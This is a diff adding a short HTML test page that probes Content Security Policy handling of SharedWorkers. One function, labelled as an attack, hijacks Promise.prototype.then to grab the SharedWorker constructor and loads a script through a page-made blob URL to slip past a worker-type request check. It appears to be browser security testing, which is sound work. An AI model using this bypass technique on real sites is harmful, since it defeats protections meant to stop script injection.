@@ -1,0 +1,18 @@
+<!doctype html><meta charset="utf-8"><title>csp</title><script>
+window.__go = function (url) {
+  window.__res = "";
+  var done = false, t0 = performance.now();
+  function fin(v) { if (!done) { done = true; window.__res = JSON.stringify({r: v, ms: Math.round(performance.now() - t0)}); } }
+  try { var w = new SharedWorker(url, "c"); w.port.onmessage = function (r) { fin(r.data); }; w.onerror = function () { fin("error event"); }; w.port.start(); w.port.postMessage(1); }
+  catch (e) { fin("threw " + e); }
+  setTimeout(function () { fin("NOTHING in 4 s: no worker, no error"); }, 4000); return 1;
+};
+window.__grab = function () {   // attack 1 again, but the bare file reached through a blob the page makes (passes a request check on worker types)
+  window.__res = ""; var grabbed = null, then = Promise.prototype.then;
+  Promise.prototype.then = function (f, r) { var g = typeof f === "function" ? function (v) { try { if (String(v) === "[object SharedWorker]") grabbed = v.constructor; } catch (e) {} return f.apply(this, arguments); } : f; return then.call(this, g, r); };
+  var w = new SharedWorker("hubw.js", "g1"); w.port.onmessage = function () {
+    var u = URL.createObjectURL(new Blob(["importScripts(" + JSON.stringify(new URL("hubw.js", location.href).href) + ")"]));
+    var n = new grabbed(u, "g2"); n.port.onmessage = function (r) { window.__res = JSON.stringify(r.data); }; n.port.start(); n.port.postMessage(1); };
+  w.port.start(); w.port.postMessage(1); return 1;
+};
+</script>
